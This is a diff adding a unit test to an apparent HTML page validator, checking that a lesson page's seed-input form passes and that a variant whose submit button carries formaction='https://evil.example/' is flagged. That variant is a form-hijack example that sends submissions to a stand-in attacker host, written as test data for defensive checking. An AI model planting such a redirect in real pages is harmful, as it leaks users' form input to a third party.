@@ -145,6 +145,17 @@ for (const [name, head, body] of PAYLOADS) {
   });
 }
 
+void test('the seed control of a lesson page passes, and a formaction on it does not (P1-23)', () => {
+  const control =
+    '<form data-seed-control><label for="s">Seed</label><input id="s" type="text" inputmode="numeric" autocomplete="off" spellcheck="false" maxlength="20" disabled><button type="submit" disabled>Re-run</button></form>';
+  assert.deepEqual(checkPage(page('', control), required, 'en/index.html'), []);
+  const hijack = control.replace(
+    'type="submit"',
+    'type="submit" formaction="https://evil.example/"',
+  );
+  assert.ok(checkPage(page('', hijack), required, 'en/index.html').length > 0);
+});
+
 void test('the required footer items must be real elements, not comments', () => {
   const commented = `<!-- <aside data-disclaimer>${required.disclaimer}</aside> <p data-trademark>${required.trademark}</p> <a href="${SECURITY_LINK}">Security policy</a> -->`;
   const problems = checkPage(page('', '', commented), required, 'en/index.html');
